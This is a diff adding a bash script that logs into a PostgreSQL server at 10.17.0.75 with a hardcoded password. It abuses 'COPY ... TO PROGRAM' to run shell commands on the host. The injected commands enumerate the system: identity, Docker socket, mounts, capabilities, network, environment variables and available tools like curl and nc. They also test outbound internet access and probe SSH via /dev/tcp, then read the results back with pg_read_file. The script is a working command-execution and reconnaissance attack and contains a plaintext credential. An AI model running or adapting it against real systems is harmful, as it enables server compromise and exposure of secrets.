@@ -1,0 +1,4 @@
+#!/bin/bash
+export PGPASSWORD=mip5Nm8P7UVCpEmh
+Q="copy (select '') to program 'bash -c \"(id; hostname; cat /etc/os-release | head -3; echo ---; ls -la /var/run/docker.sock 2>&1; echo ---; mount | grep -vE cgroup | head -30; echo ---; ip addr 2>&1 | head -40; echo ---; ip route 2>&1; echo ---; cat /etc/hosts; echo ---; cat /etc/resolv.conf; echo ---; grep Cap /proc/1/status; echo ---; cat /proc/1/cmdline | tr \\0 \\ ; echo; echo ---; env | sort; echo ---; ls -la /var/lib/postgresql/; echo ---; ls / ; echo ---; which curl wget nc bash sh; echo ---; curl -s -m 5 -o /dev/null -w \\\"ext=%{http_code}\\\" https://api.github.com/ 2>&1; echo; echo ---; (echo > /dev/tcp/10.17.0.75/22) 2>/dev/null && echo SSH_OPEN || echo SSH_CLOSED; echo)\" > /tmp/enu.txt 2>&1'; select pg_read_file('/tmp/enu.txt');"
+timeout 90 psql -h 10.17.0.75 -p 5432 -U lago -d lago -At -c "$Q" 2>&1 | head -200
